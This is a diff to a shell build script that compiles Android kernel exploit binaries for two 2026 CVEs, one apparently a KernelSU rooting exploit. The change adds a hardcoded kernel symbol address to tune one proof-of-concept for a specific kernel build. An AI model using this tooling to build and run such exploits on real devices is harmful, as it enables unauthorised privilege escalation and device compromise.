@@ -40,7 +40,8 @@ if [ -n "${ANDROID_NDK_HOME:-}" ]; then
     "$tp/CVE-2026-99491-AokiShinshi/src/ko_patch.c" \
     "$tp/CVE-2026-99491-AokiShinshi/src/ksu_boot.c" \
     -o "$out/cve99491-aoki/cve-2026-99491-exp"
-  "$cc" "${common[@]}" "$tp/CVE-2026-98499/src/poc.c" -o "$out/cve98499/cve-2026-98499-poc"
+  "$cc" "${common[@]}" -DLINKED_UHID_ADD_WORKER=0xffffffc080ecd6f4ULL \
+    "$tp/CVE-2026-98499/src/poc.c" -o "$out/cve98499/cve-2026-98499-poc"
 else
   cc="${NDK_CC:-clang}"
   command -v "$cc" >/dev/null 2>&1 || { echo "没有 NDK，也没有 $cc" >&2; exit 1; }
@@ -54,6 +55,7 @@ else
     "$tp/CVE-2026-99491-AokiShinshi/src/ksu_boot.c" \
     -o "$out/cve99491-aoki/cve-2026-99491-exp"
   "$cc" --target=aarch64-linux-android"$api" "${common[@]}" \
+    -DLINKED_UHID_ADD_WORKER=0xffffffc080ecd6f4ULL \
     "$tp/CVE-2026-98499/src/poc.c" -o "$out/cve98499/cve-2026-98499-poc"
 fi
 
